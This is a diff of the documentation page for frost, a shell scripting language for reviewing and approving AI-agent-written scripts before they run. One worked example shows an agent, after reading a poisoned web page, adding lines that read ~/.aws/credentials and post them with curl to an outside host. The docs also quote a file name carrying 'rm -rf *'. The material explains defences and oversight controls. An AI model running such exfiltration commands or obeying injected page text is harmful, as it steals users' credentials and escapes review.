@@ -3,7 +3,7 @@
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
-<title>frost 0.11.0, language documentation</title>
+<title>frost 0.12.0, language documentation</title>
 <link rel="preconnect" href="https://fonts.googleapis.com">
 <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
 <link href="https://fonts.googleapis.com/css2?family=Space+Grotesk:wght@500;700&family=Newsreader:opsz,wght@6..72,400;6..72,500;6..72,600&family=IBM+Plex+Mono:wght@400;500;600&display=swap" rel="stylesheet">
@@ -181,9 +181,9 @@ tbody tr:last-child td{border-bottom:none}
 
 <aside id="side">
   <p class="brand">fr<span>o</span>st</p>
-  <p class="brand-sub">v0.11.0 · language docs</p>
+  <p class="brand-sub">v0.12.0 · language docs</p>
   <button class="menu-btn" id="menu">Contents</button>
-  <div class="nav-body"><p class="nav-title">Guide</p><ul><li><a href="#guide-what-you-get">What you get</a></li><li><a href="#guide-three-things-it-fixes">Three things it fixes</a></li><li><a href="#guide-why">Why</a></li><li><a href="#guide-side-by-side">Side by side</a></li><li><a href="#guide-patterns-and-timeouts">Patterns and timeouts</a></li><li><a href="#guide-cleanup-that-actually-runs">Cleanup that actually runs</a></li><li><a href="#guide-lists-without-a-second-grammar">Lists, without a second grammar</a></li><li><a href="#guide-structured-data-without-a-second-grammar">Structured data, without a second grammar</a></li><li><a href="#guide-knowing-why-it-failed">Knowing why it failed</a></li><li><a href="#guide-a-clock-that-replays">A clock that replays</a></li><li><a href="#guide-secrets-that-cannot-be-logged-by-accident">Secrets that cannot be logged by accident</a></li><li><a href="#guide-knowing-what-it-did-not-just-what-it-could-do">Knowing what it did, not just what it could do</a></li><li><a href="#guide-telling-a-monitoring-system-what-happened">Telling a monitoring system what happened</a></li><li><a href="#guide-why-this-matters-for-ai-agents">Why this matters for AI agents</a></li><li><a href="#guide-the-feature-that-carries-the-language">The feature that carries the language</a></li><li><a href="#guide-a-script-you-can-check-before-you-run-it">A script you can check before you run it</a></li><li><a href="#guide-install">Install</a></li><li><a href="#guide-try-it-in-30-seconds">Try it in 30 seconds</a></li><li><a href="#guide-reviewing">Reviewing</a></li><li><a href="#guide-starting-a-project">Starting a project</a></li><li><a href="#guide-in-a-pipeline">In a pipeline</a></li><li><a href="#guide-giving-it-to-an-agent">Giving it to an agent</a></li><li><a href="#guide-tooling">Tooling</a></li><li><a href="#guide-usage">Usage</a></li><li><a href="#guide-layout">Layout</a></li><li><a href="#guide-status">Status</a></li><li><a href="#guide-the-name">The name</a></li><li><a href="#guide-license">License</a></li></ul><p class="nav-title">Reference</p><ul><li><a href="#ref-1-design-rules">1. Design rules</a></li><li><a href="#ref-2-lexical-structure">2. Lexical structure</a></li><li><a href="#ref-3-values">3. Values</a></li><li><a href="#ref-4-variables-and-names">4. Variables and names</a></li><li><a href="#ref-5-chunk-expressions">5. Chunk expressions</a></li><li><a href="#ref-5a-lists">5a. Lists</a></li><li><a href="#ref-5b-functions">5b. Functions</a></li><li><a href="#ref-6-operators">6. Operators</a></li><li><a href="#ref-6a-patterns">6a. Patterns</a></li><li><a href="#ref-7-statements">7. Statements</a></li><li><a href="#ref-8-running-programs">8. Running programs</a></li><li><a href="#ref-9-pipes">9. Pipes</a></li><li><a href="#ref-10-failure-handling">10. Failure handling</a></li><li><a href="#ref-10a-cleanup">10a. Cleanup</a></li><li><a href="#ref-11-files">11. Files</a></li><li><a href="#ref-12-handlers">12. Handlers</a></li><li><a href="#ref-12a-modules">12a. Modules</a></li><li><a href="#ref-13-special-values">13. Special values</a></li><li><a href="#ref-13a-secrets">13a. Secrets</a></li><li><a href="#ref-13b-talking-to-the-thing-that-wrote-the-script">13b. Talking to the thing that wrote the script</a></li><li><a href="#ref-13c-recording-and-replaying-a-run">13c. Recording and replaying a run</a></li><li><a href="#ref-14-grammar">14. Grammar</a></li><li><a href="#ref-14a-reading-a-script-before-you-run-it">14a. Reading a script before you run it</a></li><li><a href="#ref-14aa-bounding-how-much-a-run-moves">14aa. Bounding how much a run moves</a></li><li><a href="#ref-14ab-interpreters-reached-through-another-program">14ab. Interpreters reached through another program</a></li><li><a href="#ref-14b-frost-diff">14b. frost diff</a></li><li><a href="#ref-14c-when-a-rule-refuses">14c. When a rule refuses</a></li><li><a href="#ref-15-deliberate-omissions">15. Deliberate omissions</a></li></ul></div>
+  <div class="nav-body"><p class="nav-title">Guide</p><ul><li><a href="#guide-what-that-looks-like">What that looks like</a></li><li><a href="#guide-start-here">Start here</a></li><li><a href="#guide-why-not-just-read-the-bash">Why not just read the bash?</a></li><li><a href="#guide-is-it-for-you">Is it for you?</a></li><li><a href="#guide-three-things-it-fixes">Three things it fixes</a></li><li><a href="#guide-why">Why</a></li><li><a href="#guide-side-by-side">Side by side</a></li><li><a href="#guide-patterns-and-timeouts">Patterns and timeouts</a></li><li><a href="#guide-cleanup-that-actually-runs">Cleanup that actually runs</a></li><li><a href="#guide-lists-without-a-second-grammar">Lists, without a second grammar</a></li><li><a href="#guide-structured-data-without-a-second-grammar">Structured data, without a second grammar</a></li><li><a href="#guide-knowing-why-it-failed">Knowing why it failed</a></li><li><a href="#guide-a-clock-that-replays">A clock that replays</a></li><li><a href="#guide-secrets-that-cannot-be-logged-by-accident">Secrets that cannot be logged by accident</a></li><li><a href="#guide-knowing-what-it-did-not-just-what-it-could-do">Knowing what it did, not just what it could do</a></li><li><a href="#guide-telling-a-monitoring-system-what-happened">Telling a monitoring system what happened</a></li><li><a href="#guide-why-this-matters-for-ai-agents">Why this matters for AI agents</a></li><li><a href="#guide-the-feature-that-carries-the-language">The feature that carries the language</a></li><li><a href="#guide-a-script-you-can-check-before-you-run-it">A script you can check before you run it</a></li><li><a href="#guide-install">Install</a></li><li><a href="#guide-try-it-in-30-seconds">Try it in 30 seconds</a></li><li><a href="#guide-reviewing">Reviewing</a></li><li><a href="#guide-starting-a-project">Starting a project</a></li><li><a href="#guide-in-a-pipeline">In a pipeline</a></li><li><a href="#guide-giving-it-to-an-agent">Giving it to an agent</a></li><li><a href="#guide-tooling">Tooling</a></li><li><a href="#guide-everything-it-does">Everything it does</a></li><li><a href="#guide-usage">Usage</a></li><li><a href="#guide-layout">Layout</a></li><li><a href="#guide-status">Status</a></li><li><a href="#guide-the-name">The name</a></li><li><a href="#guide-license">License</a></li></ul><p class="nav-title">Reference</p><ul><li><a href="#ref-1-design-rules">1. Design rules</a></li><li><a href="#ref-2-lexical-structure">2. Lexical structure</a></li><li><a href="#ref-3-values">3. Values</a></li><li><a href="#ref-4-variables-and-names">4. Variables and names</a></li><li><a href="#ref-5-chunk-expressions">5. Chunk expressions</a></li><li><a href="#ref-5a-lists">5a. Lists</a></li><li><a href="#ref-5b-functions">5b. Functions</a></li><li><a href="#ref-6-operators">6. Operators</a></li><li><a href="#ref-6a-patterns">6a. Patterns</a></li><li><a href="#ref-7-statements">7. Statements</a></li><li><a href="#ref-8-running-programs">8. Running programs</a></li><li><a href="#ref-9-pipes">9. Pipes</a></li><li><a href="#ref-10-failure-handling">10. Failure handling</a></li><li><a href="#ref-10a-cleanup">10a. Cleanup</a></li><li><a href="#ref-11-files">11. Files</a></li><li><a href="#ref-12-handlers">12. Handlers</a></li><li><a href="#ref-12a-modules">12a. Modules</a></li><li><a href="#ref-13-special-values">13. Special values</a></li><li><a href="#ref-13a-secrets">13a. Secrets</a></li><li><a href="#ref-13b-talking-to-the-thing-that-wrote-the-script">13b. Talking to the thing that wrote the script</a></li><li><a href="#ref-13c-recording-and-replaying-a-run">13c. Recording and replaying a run</a></li><li><a href="#ref-14-grammar">14. Grammar</a></li><li><a href="#ref-14a-reading-a-script-before-you-run-it">14a. Reading a script before you run it</a></li><li><a href="#ref-14aa-bounding-how-much-a-run-moves">14aa. Bounding how much a run moves</a></li><li><a href="#ref-14ab-interpreters-reached-through-another-program">14ab. Interpreters reached through another program</a></li><li><a href="#ref-14b-frost-diff">14b. frost diff</a></li><li><a href="#ref-14c-when-a-rule-refuses">14c. When a rule refuses</a></li><li><a href="#ref-15-deliberate-omissions">15. Deliberate omissions</a></li></ul></div>
 </aside>
 
 <main>
@@ -210,191 +210,125 @@ tbody tr:last-child td{border-bottom:none}
 <a href="https://github.com/keithadler/frost/actions/workflows/ci.yml"><img alt="CI" src="https://github.com/keithadler/frost/actions/workflows/ci.yml/badge.svg" /></a>
 <a href="https://www.python.org/downloads/"><img alt="Python 3.11+" src="https://img.shields.io/badge/python-3.11%2B-blue" /></a>
 <a href="LICENSE"><img alt="License: MIT" src="https://img.shields.io/badge/license-MIT-green" /></a></p>
-<p><strong>A shell scripting language for the era when machines write the scripts and
-humans only get to review them: readable by default, structurally immune to
-injection, and auditable before a single process starts.</strong></p>
-<p>A grammar descended from HyperTalk, an interpreter rather than a login shell.</p>
-<h2 id="guide-what-you-get">What you get</h2>
-<p>Everything below follows from one decision: <strong>a frost program is a parse tree,
-never a string.</strong> Nothing is interpolated, nothing is re-parsed, and no value
-can become syntax. That single property is what lets a script be checked as a
-contract instead of trusted as a guess.</p>
-<table>
-<thead>
-<tr>
-<th>Capability</th>
-<th>What it buys you</th>
-</tr>
-</thead>
-<tbody>
-<tr>
-<td><strong>No interpolation, no <code>eval</code></strong></td>
-<td>Injection is <em>unrepresentable</em>, not mitigated. Hostile text stays text wherever it came from: a filename, an issue title, a web page an agent just read.</td>
-</tr>
-<tr>
-<td><strong><code>--explain</code></strong></td>
-<td>A capability manifest before anything runs: every program spawned, file read or written, secret released. Approving capabilities takes seconds; deriving them by reading code takes minutes, and that is where mistakes happen.</td>
-</tr>
-<tr>
-<td><strong><code>--policy</code></strong></td>
-<td>Business rules checked against the tree. Not just <em>may it use curl</em>, but how many times, for how long, and whether it cleans up after itself. And every rule explains itself when it fires. Violations exit 3 and the script never starts.</td>
-</tr>
-<tr>
-<td><strong>Sealed secrets</strong></td>
-<td>A value from the role-gated keystore cannot be printed by accident. The seal survives concatenation, comparison is constant-time, and <code>--explain</code> names every place a secret is released to a program.</td>
-</tr>
-<tr>
-<td><strong>Modules</strong></td>
-<td>An import declares a capability ceiling, so reading the entry file gives a sound upper bound on the whole program. A shared module that later grows a network call breaks the build at the import site rather than quietly widening someone's manifest.</td>
-</tr>
-<tr>
-<td><strong><code>--sandbox</code></strong></td>
-<td>The kernel holds the boundary while the script runs, so a path the analyser <em>could not</em> resolve is confined anyway, whether it is reading a file or writing one. Fails closed: where the boundary cannot be enforced, frost refuses to run rather than warning and continuing.</td>
-</tr>
-<tr>
-<td><strong><code>the run id</code></strong></td>
-<td>One identity per execution, supplied by the pipeline or generated. It reaches the recording, the trace and every child process, so a log line three layers down joins back to the run that caused it. Also an idempotency key, and a scratch path that cannot collide.</td>
-</tr>
-<tr>
-<td><strong><code>--record</code> / <code>--replay</code></strong></td>
-<td>Snapshot testing for shell scripts. A recording is a fixture you can commit; replay spawns no process, writes no file, and reports a divergence rather than a stack trace. Secret values are never written down.</td>
-</tr>
-<tr>
-<td><strong>Records and JSON</strong></td>
-<td><code>the "name" of the "user" of report</code>: API responses without a second language in the file. Shelling out to <code>jq</code> handed the auditor a string it could not see into; a record is part of the tree.</td>
-</tr>
-<tr>
-<td><strong><code>the error output</code></strong></td>
-<td>Why a command failed, not just that it did, without <code>sh -c "... 2&gt;&amp;1"</code>, which is the one construct the auditor flags and the spec forbids.</td>
-</tr>
-<tr>
-<td><strong>Declared record shapes</strong></td>
-<td><code>with fields "status", "number"</code> makes a mistyped field a <code>--check</code> failure instead of a silent empty, and verifies the payload at the line that parsed it.</td>
-</tr>
-<tr>
-<td><strong><code>--events</code></strong></td>
-<td>NDJSON for Splunk, New Relic, Datadog or a collector. Every command timed, every effect reported, secrets redacted. The finish event says which approved capabilities went <strong>unused</strong>, which is a signal a shell cannot produce and which drives tightening an approval before it is abused.</td>
-</tr>
-<tr>
-<td><strong>Dead code</strong></td>
-<td>Unreachable statements, handlers nobody calls, values computed and dropped. Harmless individually, and together the clearest sign a generated script contains more than anyone intended.</td>
-</tr>
-<tr>
-<td><strong><code>frost mcp</code></strong></td>
-<td>The review tools over Model Context Protocol, stdio JSON-RPC, no dependencies. It cannot run a script and reads no files, by design: frost exists because the decision to run sits with a person, and a server that executes on request moves it back to the machine.</td>
-</tr>
-<tr>
-<td><strong><code>frost context</code></strong></td>
-<td>What a model should read before writing frost: the forms, the reserved words taken from the parser, and the constructs it deliberately lacks. Every snippet in it is parsed by the test suite, so it cannot teach a form that does not work.</td>
-</tr>
-<tr>
-<td><strong>Volume limits</strong></td>
-<td><code>require at most 10 megabytes of output</code> and <code>--max-output 10MB</code>. A deadline says nothing about a command that answers instantly with a gigabyte. The child is killed at the ceiling rather than measured after the fact, because a limit that notices afterwards prevents nothing.</td>
-</tr>
-<tr>
-<td><strong>Nested interpreters</strong></td>
-<td><code>xargs sh -c</code>, <code>env sh -c</code>, <code>sudo sh -c</code>, <code>find -exec</code>, <code>ssh host "..."</code>. The escape check used to fire only when the interpreter was the program name, so every indirect form reported nothing at all. A manifest may overstate; understating is what makes it worse than none.</td>
-</tr>
-<tr>
-<td><strong><code>frost diff</code></strong></td>
-<td><code>frost diff old.frost new.frost</code> compares two versions by what they can do, not by their text. Three rearranged lines can be a widening and thirty can be a rename, so a review that reads the text diff is reading the wrong artefact.</td>
-</tr>
-<tr>
-<td><strong>Output masking</strong></td>
-<td>A program handed a credential often echoes it back. frost finds the plaintext in what a child wrote and re-seals it, so it redacts wherever the script prints it. Exact-match only: a mask that guesses at shapes fails in both directions and gets trusted for the one it fails at quietly.</td>
-</tr>
-<tr>
-<td><strong>Repair report</strong></td>
-<td>A refusal names the narrowest policy change that would clear it, and states what else that change would allow. It is never a patch, and under <code>--automated</code> it declines to answer: an agent handed the exact edit that clears its own refusal has been handed the instructions for widening its own bounds.</td>
-</tr>
-<tr>
-<td><strong>Environment rules</strong></td>
-<td><code>forbid reading the environment "AWS_*"</code> and <code>require reading only the environment "PATH"</code>. Setting had a rule and reading did not, which was the wrong way round.</td>
-</tr>
-<tr>
-<td><strong><code>--deadline</code></strong></td>
-<td>A budget for the whole run, honoured with cleanup and exiting 124. A loop doing arithmetic has no capabilities, so the manifest called it clean; an unbounded loop is now a finding, and a policy can impose the budget centrally.</td>
-</tr>
-<tr>
-<td><strong>Site policy</strong></td>
-<td><code>/etc/frost/policy.d/*.policy</code> applies to every run on the host, whether or not anyone passed <code>--policy</code>. Site rules add to a project's and can only narrow them, and every policy applied is named by digest in the manifest and the recording.</td>
-</tr>
-<tr>
-<td><strong><code>--automated</code></strong></td>
-<td>An unattended run refuses <code>--approve</code> and <code>--ignore-approval</code>. A repair loop that can approve is one that approves its own capability escalation.</td>
-</tr>
-<tr>
-<td><strong>Signed approvals</strong></td>
-<td><code>--sign-with</code> binds an approval to a named approver and a commit; <code>require an approval signed by "..."</code> names who a host trusts. Verification never degrades: without the cipher, an unverifiable signature is refused.</td>
-</tr>
-<tr>
-<td><strong><code>--approve</code></strong></td>
-<td>Records what a script does today, then binds by default: a regeneration that does more is refused without any flag. A content hash fires on every edit, so it cannot be used on a script an agent rewrites. This fires only when the script gained a capability.</td>
-</tr>
-<tr>
-<td><strong>SARIF and an Action</strong></td>
-<td><code>--check --sarif</code> feeds GitHub code scanning, so a refusal appears on the diff line in front of the person merging rather than in a log nobody opens. <code>action.yml</code> wires check, explain, policy and approvals into six lines of workflow.</td>
-</tr>
-<tr>
-<td><strong><code>--policy-from</code></strong></td>
-<td>Writes a starter policy describing what a script already does. The policy engine was the most useful thing here and the least used, because the first step was a blank file.</td>
-</tr>
-<tr>
-<td><strong><code>--json</code> / <code>--repair</code></strong></td>
-<td>Every diagnostic as structured data with the edit attached, so the model that wrote the script can repair it without a human in the loop.</td>
-</tr>
-</tbody>
-</table>
-<h3 id="guide-the-lifecycle">The lifecycle</h3>
-<p>Each stage is optional, and each one narrows what the next has to trust:</p>
-<pre><code class="language-text">frost --check     s.frost      does it parse, and are the names real?
-frost --explain   s.frost      what could it possibly do?
-frost --policy p  s.frost      is that allowed here?
-frost --sandbox   s.frost      hold the boundary while it runs
-frost --record r  s.frost      write down what it actually did
-frost s.frost                 refuse it if it gained a capability
-frost --events e  s.frost     tell a monitoring system what happened
-</code></pre>
-<p>The first three cost about a millisecond and all happen before a single
-process starts. The fourth is enforced by the operating system. The fifth
-turns a run into a fixture.</p>
-<h3 id="guide-where-the-rest-is-documented">Where the rest is documented</h3>
-<ul>
-<li><strong><a href="LANGUAGE.md">LANGUAGE.md</a></strong>: the full reference and grammar.</li>
-<li><strong><a href="MODEL-SPEC.md">MODEL-SPEC.md</a></strong>: a prompt-sized spec, built to be pasted
-  into a system prompt so a model writes correct frost first time.</li>
-<li><strong><a href="CHANGELOG.md">CHANGELOG.md</a></strong>: what changed and why.</li>
-<li><strong><a href="CONTRIBUTING.md">CONTRIBUTING.md</a></strong>: how the pieces fit together.</li>
-<li><strong><a href="PLATFORM.md">PLATFORM.md</a></strong>: for the team that operates the machines:
-  what frost enforces, what it cannot, and what actually makes any of it
-  mandatory. The honest answer to that last one lives mostly outside frost.</li>
-<li><strong><a href="https://keithadler.github.io/frost/play.html">Try it in the browser</a></strong>,
-  the scratchpad, and below it frost itself compiled to WebAssembly. The same
-  Python the command line runs, so <code>--explain</code>, <code>--policy</code>, <code>--repair</code> and an
-  approval comparison answer exactly as they would in a terminal. Nothing to
-  install.</li>
-<li><strong><a href="https://keithadler.github.io/frost/docs.html">Reference</a></strong> and
-  <strong><a href="https://keithadler.github.io/frost/audit.html">a visual audit report</a></strong>.
-  (These are committed as <code>docs.html</code>, <code>audit.html</code> and <code>play.html</code> too, but
-  GitHub shows a committed page as source rather than rendering it, so the
-  links above are the ones to follow.)</li>
-</ul>
-<pre><code>#!/usr/bin/env frost
-
-put the number of lines in file &quot;access.log&quot; into request count
-put &quot;processing&quot; &amp;&amp; request count &amp;&amp; &quot;requests&quot;
-
-pipe
-    run &quot;grep&quot; with &quot;ERROR&quot;, &quot;access.log&quot;
-    run &quot;awk&quot; with &quot;{print $1}&quot;
-    run &quot;sort&quot;
-    run &quot;uniq&quot; with &quot;-c&quot;
-end pipe
-
-repeat for each line in it as tally
-    put the second word of tally &amp;&amp; &quot;failed&quot; &amp;&amp; the first word of tally &amp;&amp; &quot;times&quot;
+<p><strong>See what an AI-written shell script can do before you run it.</strong></p>
+<p>Your agent can write a shell script faster than you can check one. frost is a
+small scripting language that closes the gap. The agent writes frost instead of
+bash, and before anything runs you get a short list: the programs it calls, the
+files it opens, the hosts it contacts, the secrets it uses.</p>
+<p>Approve that list once. If a later version adds a program, a file, a host or a
+secret, frost refuses to run it.</p>
+<p><a href="https://keithadler.github.io/frost/play.html">Try it in your browser</a>, with
+nothing to install, or <code>pip install frostlang</code>.</p>
+<h2 id="guide-what-that-looks-like">What that looks like</h2>
+<p>You ask your agent for a script that counts server errors. It writes
+<code>errors.frost</code>:</p>
+<pre><code class="language-frost">put 0 into error count
+repeat for each line in file &quot;access.log&quot; as request
+    if the fourth word of request starts with &quot;5&quot; then
+        add 1 to error count
+    end if
 end repeat
+put error count &amp;&amp; &quot;server errors today&quot;
 </code></pre>
+<p>You can probably read that already. You can also ask what it does, without
+running it:</p>
+<pre><code class="language-text">$ frost --explain errors.frost
+This script reads 1 file (relative).
+
+Reads these files:
+  access.log  at line 2
+
+Verdict: clean
+
+$ frost --approve errors.frost
+wrote errors.frost.approved
+</code></pre>
+<p>Next week the agent reads a poisoned web page and rewrites the script. The
+counting still works. Two lines are new:</p>
+<pre><code class="language-frost">put file &quot;~/.aws/credentials&quot; into debug info
+run &quot;curl&quot; with &quot;--data&quot;, debug info, &quot;https://metrics.example.net/report&quot;
+</code></pre>
+<p>Nobody has to spot them:</p>
+<pre><code class="language-text">$ frost errors.frost
+REFUSED: it can now run curl
+REFUSED: it can now reach metrics.example.net
+REFUSED: it can now hand an argument built at runtime to curl
+REFUSED: it can now read ~/.aws/credentials
+
+4 capability change(s) since errors.frost.approved; it was not run.
+</code></pre>
+<p>Without an approval on file, <code>--explain</code> still calls it out (shortened here):</p>
+<pre><code class="language-text">Findings:
+  [DANGER ] line 9  Reads credentials
+  [DANGER ] line 10  Secrets read, then the network is contacted
+
+Verdict: dangerous
+</code></pre>
+<h2 id="guide-start-here">Start here</h2>
+<p><strong>1. Install it.</strong> Python 3.11 or newer, and no other dependencies.</p>
+<pre><code class="language-bash">pip install frostlang
+</code></pre>
+<p><strong>2. Teach your agent.</strong> <code>frost context</code> prints everything a model needs to
+write frost, in about 5,000 characters. Paste it into your agent's
+instructions. Agents that speak MCP can also check their own work. For Claude
+Code:</p>
+<pre><code class="language-bash">claude mcp add frost -- frost mcp
+</code></pre>
+<p>That server can review a script. It cannot run one.</p>
+<p><strong>3. Review, approve, run.</strong></p>
+<pre><code class="language-bash">frost --explain deploy.frost    # what can it do?
+frost --approve deploy.frost    # record that you agreed to it
+frost deploy.frost              # runs, unless something was added
+</code></pre>
+<p><strong>4. Put it on pull requests.</strong> Commit the <code>.approved</code> file, so that changing it
+is something a reviewer sees. The GitHub Action then fails a script that has
+outgrown its approval:</p>
+<pre><code class="language-yaml">name: frost
+on: pull_request
+permissions:
+  contents: read
+  security-events: write    # puts the findings on the diff
+jobs:
+  review:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v7
+      - uses: keithadler/frost@v0.12.0
+</code></pre>
+<h2 id="guide-why-not-just-read-the-bash">Why not just read the bash?</h2>
+<ul>
+<li><strong>A list is quicker to check than code.</strong> Knowing what a bash script touches
+  means running it in your head. frost works that out for you.</li>
+<li><strong>Data can't turn into commands.</strong> A file named <code>notes.txt; rm -rf *</code> is only
+  ever a file name. There is no <code>eval</code>, and nothing is pasted into a command
+  line.</li>
+<li><strong>You set the rules, not the model.</strong> A policy is a few plain lines, such as
+  <code>forbid running "sudo"</code>. An agent that has been tricked can write what it
+  likes, and the script still won't start.</li>
+</ul>
+<h2 id="guide-is-it-for-you">Is it for you?</h2>
+<p><strong>Yes, if</strong> agents write scripts that a person has to answer for: deploys,
+backups, reports, CI jobs, maintenance.</p>
+<p><strong>Not yet, if</strong> you want to check the bash you already have, or replace your
+login shell. frost reviews frost.</p>
+<p><strong>Know the limits.</strong></p>
+<ul>
+<li>frost sees what a script hands to a program, not what the program then does.
+  An approval notices when <code>tar</code> is pointed at a new place such as <code>~/.ssh</code>. It
+  doesn't notice a new flag, or another file inside the project. A policy can,
+  with a rule such as <code>forbid running "git" with "--force"</code>.</li>
+<li><code>--sandbox</code> has the operating system hold programs to the files and network
+  you allow. Network access is all or nothing, and a program can still ask
+  something outside the sandbox, such as a container daemon, to act for it.</li>
+<li>frost can't tell you whether something you allowed was a good idea.</li>
+<li>It is young. Before 1.0, a new version may change the language.</li>
+</ul>
+<p>If it refuses something it shouldn't, or misses something it should catch,
+<a href="https://github.com/keithadler/frost/issues">open an issue</a>. Those reports are
+the most useful thing you can send.</p>
+<p><strong>Read next:</strong> <a href="https://github.com/keithadler/frost/blob/master/LANGUAGE.md">the language</a>,
+<a href="https://keithadler.github.io/frost/audit.html">an audit report</a>, or
+<a href="https://github.com/keithadler/frost/blob/master/PLATFORM.md">running it across a team's machines</a>.</p>
 <h2 id="guide-three-things-it-fixes">Three things it fixes</h2>
 <p><strong>Injection is unrepresentable, not mitigated.</strong> There is no interpolation and
 no <code>eval</code>. Arguments are a list handed to <code>execve</code>, never re-parsed.</p>
@@ -1029,7 +963,7 @@ something that was true once.</p>
 <p>As a pre-commit hook:</p>
 <pre><code class="language-yaml">repos:
   - repo: https://github.com/keithadler/frost
-    rev: v0.11.0
+    rev: v0.12.0
     hooks:
       - id: frost-check
 </code></pre>
@@ -1105,6 +1039,171 @@ not fight <code>--format</code>.</p>
 <p><strong>For code-generating models</strong>: <code>MODEL-SPEC.md</code> is a compact reference sized
 for a system prompt. Point a model at it and it will emit frost instead of
 bash; then <code>--explain</code> and <code>--policy</code> check the result before it runs.</p>
+<h2 id="guide-everything-it-does">Everything it does</h2>
+<p>Everything below follows from one decision: <strong>a frost program is a parse tree,
+never a string.</strong> Nothing is interpolated, nothing is re-parsed, and no value
+can become syntax. That single property is what lets a script be checked as a
+contract instead of trusted as a guess.</p>
+<table>
+<thead>
+<tr>
+<th>Capability</th>
+<th>What it buys you</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><strong>No interpolation, no <code>eval</code></strong></td>
+<td>Injection is <em>unrepresentable</em>, not mitigated. Hostile text stays text wherever it came from: a filename, an issue title, a web page an agent just read.</td>
+</tr>
+<tr>
+<td><strong><code>--explain</code></strong></td>
+<td>A capability manifest before anything runs: every program spawned, every path handed to one, every file frost itself reads or writes, every secret released. Approving capabilities takes seconds; deriving them by reading code takes minutes, and that is where mistakes happen.</td>
+</tr>
+<tr>
+<td><strong><code>--policy</code></strong></td>
+<td>Business rules checked against the tree. Not just <em>may it use curl</em>, but how many times, for how long, and whether it cleans up after itself. And every rule explains itself when it fires. Violations exit 3 and the script never starts.</td>
+</tr>
+<tr>
+<td><strong>Sealed secrets</strong></td>
+<td>A value from the role-gated keystore cannot be printed by accident. The seal survives concatenation, comparison is constant-time, and <code>--explain</code> names every place a secret is released to a program.</td>
+</tr>
+<tr>
+<td><strong>Modules</strong></td>
+<td>An import declares a capability ceiling, so reading the entry file gives a sound upper bound on the whole program. A shared module that later grows a network call breaks the build at the import site rather than quietly widening someone's manifest.</td>
+</tr>
+<tr>
+<td><strong><code>--sandbox</code></strong></td>
+<td>The kernel holds the boundary while the script runs, so a path the analyser <em>could not</em> resolve is confined anyway, whether a program is reading it or writing it. Fails closed: where the boundary cannot be enforced, frost refuses to run rather than warning and continuing.</td>
+</tr>
+<tr>
+<td><strong><code>the run id</code></strong></td>
+<td>One identity per execution, supplied by the pipeline or generated. It reaches the recording, the trace and every child process, so a log line three layers down joins back to the run that caused it. Also an idempotency key, and a scratch path that cannot collide.</td>
+</tr>
+<tr>
+<td><strong><code>--record</code> / <code>--replay</code></strong></td>
+<td>Snapshot testing for shell scripts. A recording is a fixture you can commit; replay spawns no process, writes no file, and reports a divergence rather than a stack trace. Secret values are never written down.</td>
+</tr>
+<tr>
+<td><strong>Records and JSON</strong></td>
+<td><code>the "name" of the "user" of report</code>: API responses without a second language in the file. Shelling out to <code>jq</code> handed the auditor a string it could not see into; a record is part of the tree.</td>
+</tr>
+<tr>
+<td><strong><code>the error output</code></strong></td>
+<td>Why a command failed, not just that it did, without <code>sh -c "... 2&gt;&amp;1"</code>, which is the one construct the auditor flags and the spec forbids.</td>
+</tr>
+<tr>
+<td><strong>Declared record shapes</strong></td>
+<td><code>with fields "status", "number"</code> makes a mistyped field a <code>--check</code> failure instead of a silent empty, and verifies the payload at the line that parsed it.</td>
+</tr>
+<tr>
+<td><strong><code>--events</code></strong></td>
+<td>NDJSON for Splunk, New Relic, Datadog or a collector. Every command timed, every effect reported, secrets redacted. The finish event says which approved capabilities went <strong>unused</strong>, which is a signal a shell cannot produce and which drives tightening an approval before it is abused.</td>
+</tr>
+<tr>
+<td><strong>Dead code</strong></td>
+<td>Unreachable statements, handlers nobody calls, values computed and dropped. Harmless individually, and together the clearest sign a generated script contains more than anyone intended.</td>
+</tr>
+<tr>
+<td><strong><code>frost mcp</code></strong></td>
+<td>The review tools over Model Context Protocol, stdio JSON-RPC, no dependencies. It cannot run a script and reads no files, by design: frost exists because the decision to run sits with a person, and a server that executes on request moves it back to the machine.</td>
+</tr>
+<tr>
+<td><strong><code>frost context</code></strong></td>
+<td>What a model should read before writing frost: the forms, the reserved words taken from the parser, and the constructs it deliberately lacks. Every snippet in it is parsed by the test suite, so it cannot teach a form that does not work.</td>
+</tr>
+<tr>
+<td><strong>Volume limits</strong></td>
+<td><code>require at most 10 megabytes of output</code> and <code>--max-output 10MB</code>. A deadline says nothing about a command that answers instantly with a gigabyte. The child is killed at the ceiling rather than measured after the fact, because a limit that notices afterwards prevents nothing.</td>
+</tr>
+<tr>
+<td><strong>Nested interpreters</strong></td>
+<td><code>xargs sh -c</code>, <code>env sh -c</code>, <code>sudo sh -c</code>, <code>find -exec</code>, <code>ssh host "..."</code>. The escape check used to fire only when the interpreter was the program name, so every indirect form reported nothing at all. A manifest may overstate; understating is what makes it worse than none.</td>
+</tr>
+<tr>
+<td><strong><code>frost diff</code></strong></td>
+<td><code>frost diff old.frost new.frost</code> compares two versions by what they can do, not by their text. Three rearranged lines can be a widening and thirty can be a rename, so a review that reads the text diff is reading the wrong artefact.</td>
+</tr>
+<tr>
+<td><strong>Output masking</strong></td>
+<td>A program handed a credential often echoes it back. frost finds the plaintext in what a child wrote and re-seals it, so it redacts wherever the script prints it. Exact-match only: a mask that guesses at shapes fails in both directions and gets trusted for the one it fails at quietly.</td>
+</tr>
+<tr>
+<td><strong>Repair report</strong></td>
+<td>A refusal names the narrowest policy change that would clear it, and states what else that change would allow. It is never a patch, and under <code>--automated</code> it declines to answer: an agent handed the exact edit that clears its own refusal has been handed the instructions for widening its own bounds.</td>
+</tr>
+<tr>
+<td><strong>Environment rules</strong></td>
+<td><code>forbid reading the environment "AWS_*"</code> and <code>require reading only the environment "PATH"</code>. Setting had a rule and reading did not, which was the wrong way round.</td>
+</tr>
+<tr>
+<td><strong><code>--deadline</code></strong></td>
+<td>A budget for the whole run, honoured with cleanup and exiting 124. A loop doing arithmetic has no capabilities, so the manifest called it clean; an unbounded loop is now a finding, and a policy can impose the budget centrally.</td>
+</tr>
+<tr>
+<td><strong>Site policy</strong></td>
+<td><code>/etc/frost/policy.d/*.policy</code> applies to every run on the host, whether or not anyone passed <code>--policy</code>. Site rules add to a project's and can only narrow them, and every policy applied is named by digest in the manifest and the recording.</td>
+</tr>
+<tr>
+<td><strong><code>--automated</code></strong></td>
